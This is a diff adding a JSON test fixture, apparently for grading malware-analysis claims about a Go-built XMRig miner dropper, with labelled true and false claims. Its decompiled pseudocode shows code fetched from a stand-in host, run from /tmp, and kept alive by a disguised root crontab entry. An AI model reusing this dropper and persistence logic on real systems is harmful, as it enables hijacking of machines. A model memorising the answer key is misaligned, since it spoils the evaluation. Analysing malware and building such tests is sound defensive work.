@@ -1,0 +1,31 @@
+{
+ "name": "Go-built miner dropper (strings, imports)",
+ "about": "Mining is shown by strings; claims of credential theft, injection and anti-analysis are not.",
+ "sample": {"kind": "elf", "names": ["kworker"], "families": ["Cryptocurrency miner"],
+   "yara": {"matches": [{"rule": "MAL_XMRIG_Miner", "tags": ["miner"], "description": "XMRig CPU miner"}]},
+   "malwarebazaar": {"status": "found", "signature": "CoinMiner", "tags": ["elf", "xmrig", "miner"]}},
+ "ghidra": {
+   "imports": ["os/exec.Command", "net/http.Get", "os.WriteFile"],
+   "functions": [
+     {"name": "main.main", "address": "00401000", "size": 800, "score": 12, "why": ["calls net/http.Get", "calls os/exec.Command"]},
+     {"name": "main.persist", "address": "00402000", "size": 300, "score": 9, "why": ["writes a file"]},
+     {"name": "main.checkVM", "address": "00403000", "size": 150, "score": 2, "why": []}],
+   "strings": [
+     {"address": "00500000", "value": "stratum+tcp://pool.example.net:3333", "used_by": ["main.main"]},
+     {"address": "00500040", "value": "http://198.51.100.23/xmrig", "used_by": ["main.main"]},
+     {"address": "00500080", "value": "*/10 * * * * /usr/bin/kworker", "used_by": ["main.persist"]},
+     {"address": "005000c0", "value": "/var/spool/cron/root", "used_by": ["main.persist"]}],
+   "decompiled": [
+     {"name": "main.main", "address": "00401000", "c": "void main.main(void) {\n  net/http.Get(\"http://198.51.100.23/xmrig\");\n  os.WriteFile(\"/tmp/.k\", body, 0755);\n  os/exec.Command(\"/tmp/.k\", \"-o\", \"stratum+tcp://pool.example.net:3333\").Start();\n}"},
+     {"name": "main.persist", "address": "00402000", "c": "void main.persist(void) {\n  os.WriteFile(\"/var/spool/cron/root\", \"*/10 * * * * /usr/bin/kworker\", 0600);\n}"},
+     {"name": "main.checkVM", "address": "00403000", "c": "bool main.checkVM(void) {\n  return runtime.NumCPU() < 2;\n}"}]},
+ "claims": [
+   {"truth": true, "text": "It is an XMRig-based cryptocurrency miner.", "kind": "family", "confidence": "confirmed", "family": "XMRig", "evidence": ["yara:MAL_XMRIG_Miner"], "expect": "likely"},
+   {"truth": true, "text": "It mines Monero through a stratum pool.", "kind": "capability", "confidence": "confirmed", "evidence": ["0x00500000"]},
+   {"truth": true, "text": "It downloads the miner binary from 198.51.100.23.", "kind": "capability", "confidence": "confirmed", "evidence": ["0x00401000", "0x00500040"]},
+   {"truth": true, "text": "It persists with a root crontab entry every 10 minutes.", "kind": "persistence", "confidence": "confirmed", "evidence": ["0x00402000", "0x005000c0"]},
+   {"truth": false, "why": "no credential stores", "text": "It steals SSH credentials and passwords.", "kind": "capability", "confidence": "likely", "evidence": ["0x00401000"]},
+   {"truth": false, "why": "no cross-process write", "text": "It injects itself into other processes.", "kind": "evasion", "confidence": "likely", "evidence": ["0x00401000"]},
+   {"truth": false, "why": "a CPU count is not a debugger or VM check", "text": "It detects virtual machines and debuggers to evade analysis.", "kind": "evasion", "confidence": "confirmed", "evidence": ["0x00403000"]},
+   {"truth": false, "why": "invented function", "text": "It deletes system logs.", "kind": "evasion", "confidence": "confirmed", "evidence": ["main.wipeLogs"]}]
+}
